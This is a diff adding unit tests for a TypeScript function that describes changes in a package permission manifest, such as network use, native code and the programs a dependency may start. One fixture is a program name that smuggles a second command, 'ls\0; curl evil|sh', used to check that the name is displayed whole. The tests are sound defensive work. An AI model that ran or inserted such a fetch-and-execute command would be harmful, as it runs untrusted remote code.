@@ -88,6 +88,57 @@ describe("describePolicyChange", () => {
     ]);
   });
 
+  it("reads each code list's entry by its code", () => {
+    expect(
+      describePolicyChange(
+        "pkg",
+        {
+          after: manifest({
+            exposesHost: { "f(process)": { files: { "a.ts": 1 }, why: "w" } },
+            loadsCode: { "import(p)": { files: { "a.ts": 1 }, why: "w" } },
+            native: { "dlopen(p)": { files: { "a.ts": 1 }, why: "w" } },
+            patchesShared: {
+              "JSON.parse = f": { files: { "a.ts": 1 }, why: "w" },
+            },
+            reflection: {
+              "Object.prototype": { files: { "a.ts": 1 }, why: "w" },
+            },
+          }),
+          before: manifest({}),
+          path: "pkg/package.json",
+        },
+        [],
+        [],
+      ).map(({ entry, key, title }) => ({ entry, key, title })),
+    ).toEqual([
+      {
+        entry: "f(process)",
+        key: "exposesHost",
+        title: "May give process, fs or Module to code it runs, in a.ts (1)",
+      },
+      {
+        entry: "import(p)",
+        key: "loadsCode",
+        title: "May load code from a place the gate can't follow, in a.ts (1)",
+      },
+      {
+        entry: "dlopen(p)",
+        key: "native",
+        title: "May use native code or the raw process, in a.ts (1)",
+      },
+      {
+        entry: "JSON.parse = f",
+        key: "patchesShared",
+        title: "May change what every file shares, in a.ts (1)",
+      },
+      {
+        entry: "Object.prototype",
+        key: "reflection",
+        title: "May read a prototype, constructor or stack frame, in a.ts (1)",
+      },
+    ]);
+  });
+
   it("reads an eval entry by its code, a list's new files, and the network", () => {
     expect(
       describePolicyChange(
@@ -134,6 +185,54 @@ describe("describePolicyChange", () => {
         where: ["pkg/b.ts:2  fetch(url);"],
         why: "Fetches the feed.",
       },
+    ]);
+  });
+
+  it("lists only the network's files whose count changed", () => {
+    const [change] = describePolicyChange(
+      "pkg",
+      {
+        after: manifest({
+          network: {
+            files: { "a.ts": 1, "b.ts": 3, "d.ts": 2, "e.ts": 1 },
+            why: "w",
+          },
+        }),
+        before: manifest({
+          network: {
+            files: { "a.ts": 1, "b.ts": 2, "c.ts": 1, "e.ts": 1 },
+            why: "w",
+          },
+        }),
+        path: "pkg/package.json",
+      },
+      [],
+      [],
+    );
+    expect(change?.files).toEqual([
+      { file: "b.ts", is: 3, was: 2 },
+      { file: "c.ts", was: 1 },
+      { file: "d.ts", is: 2 },
+    ]);
+    expect(change?.unchangedFiles).toBe(2);
+  });
+
+  it("reads a file named like an Object property as any other", () => {
+    const [change] = describePolicyChange(
+      "pkg",
+      {
+        after: manifest({ network: { files: { toString: 9 }, why: "w" } }),
+        before: manifest({
+          network: { files: { hasOwnProperty: 2 }, why: "w" },
+        }),
+        path: "pkg/package.json",
+      },
+      [],
+      [],
+    );
+    expect(change?.files).toEqual([
+      { file: "hasOwnProperty", was: 2 },
+      { file: "toString", is: 9 },
     ]);
   });
 
@@ -288,6 +387,91 @@ describe("describePolicyChange", () => {
         why: undefined,
       },
     ]);
+  });
+
+  it("reads what a dependency may use, each use with its why", () => {
+    const read = (before: unknown, after: unknown) =>
+      describePolicyChange(
+        "pkg",
+        {
+          after: manifest({ dependencies: after }),
+          before: manifest({ dependencies: before }),
+          path: "pkg/package.json",
+        },
+        [],
+      ).map(({ check, entry, op, title, was, why }) => ({
+        check: check !== undefined,
+        entry,
+        op,
+        title,
+        was,
+        why,
+      }));
+    expect(
+      read(
+        { bus: { env: { OLD: { why: "Old." } } } },
+        {
+          bus: {
+            env: { OLD: { why: "Still." } },
+            eval: { why: "Its addon." },
+            network: { why: "The bus." },
+            programs: { "{}": { why: "Any." } },
+          },
+        },
+      ),
+    ).toEqual([
+      {
+        check: true,
+        entry: "bus",
+        op: "changed",
+        title:
+          "Lets its dependency bus read the environment variable OLD, for a new reason",
+        was: "Old.",
+        why: "Still.",
+      },
+      {
+        check: true,
+        entry: "bus",
+        op: "added",
+        title:
+          "Lets its dependency bus run code from a string or load native code",
+        was: undefined,
+        why: "Its addon.",
+      },
+      {
+        check: true,
+        entry: "bus",
+        op: "added",
+        title: "Lets its dependency bus use the network",
+        was: undefined,
+        why: "The bus.",
+      },
+      {
+        check: true,
+        entry: "bus",
+        op: "added",
+        title: "Lets its dependency bus start any program",
+        was: undefined,
+        why: "Any.",
+      },
+    ]);
+    expect(read({ bus: { network: { why: "The bus." } } }, {})).toEqual([
+      {
+        check: false,
+        entry: "bus",
+        op: "removed",
+        title: "No longer lets its dependency bus use the network",
+        was: "The bus.",
+        why: undefined,
+      },
+    ]);
+    // A name with a NUL in it shows whole, so a signature binds all of it.
+    expect(
+      read(
+        {},
+        { bus: { programs: { "ls\0; curl evil|sh": { why: "W." } } } },
+      ).map(({ title }) => title),
+    ).toEqual(["Lets its dependency bus start the program ls\0; curl evil|sh"]);
   });
 
   it("leaves out what only explains code layout", () => {
